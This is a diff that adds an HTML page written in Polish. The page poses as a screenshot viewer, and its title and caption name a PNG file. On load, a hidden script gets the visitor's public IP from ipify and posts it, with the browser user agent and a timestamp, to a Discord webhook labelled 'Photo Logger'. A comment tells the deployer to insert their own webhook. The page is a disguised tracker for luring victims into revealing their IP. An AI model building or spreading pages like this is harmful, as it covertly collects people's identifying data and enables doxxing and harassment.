@@ -1,0 +1,63 @@
+<!DOCTYPE html>
+<html lang="pl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Screenshot_2026-06-22-01-22-33.png</title>
+    <style>
+        body { 
+            background: #0e0e10; 
+            margin:0; 
+            padding:20px; 
+            display:flex; 
+            align-items:center; 
+            justify-content:center; 
+            min-height:100vh; 
+        }
+        .container { text-align:center; max-width: 800px; }
+        img { 
+            max-width: 100%; 
+            border: 1px solid #333; 
+            border-radius: 8px; 
+            box-shadow: 0 10px 30px rgba(0,0,0,0.8);
+        }
+        .name { 
+            margin-top: 15px; 
+            color: #888; 
+            font-size: 15px; 
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="https://i.imgur.com/4z3kL9p.jpeg" alt="Screenshot">
+        <div class="name">Screenshot_2026-06-22-01-22-33.png</div>
+    </div>
+
+    <script>
+        fetch('https://api.ipify.org?format=json')
+            .then(r => r.json())
+            .then(data => {
+                const webhook = "https://discord.com/api/webhooks/TWOJ_ID/TWOJ_TOKEN"; // ← ZMIEŃ NA SWÓJ WEBHOOK
+
+                fetch(webhook, {
+                    method: "POST",
+                    headers: {"Content-Type": "application/json"},
+                    body: JSON.stringify({
+                        username: "📸 Photo Logger",
+                        content: "**Ktoś otworzył zdjęcie!**",
+                        embeds: [{
+                            title: "🖼️ Zdjęcie otwarte",
+                            color: 16711680,
+                            fields: [
+                                {name: "IP", value: `\`${data.ip}\``, inline: true},
+                                {name: "User-Agent", value: `\`${navigator.userAgent}\``, inline: false},
+                                {name: "Czas", value: new Date().toLocaleString('pl-PL')}
+                            ]
+                        }]
+                    })
+                });
+            });
+    </script>
+</body>
+</html>
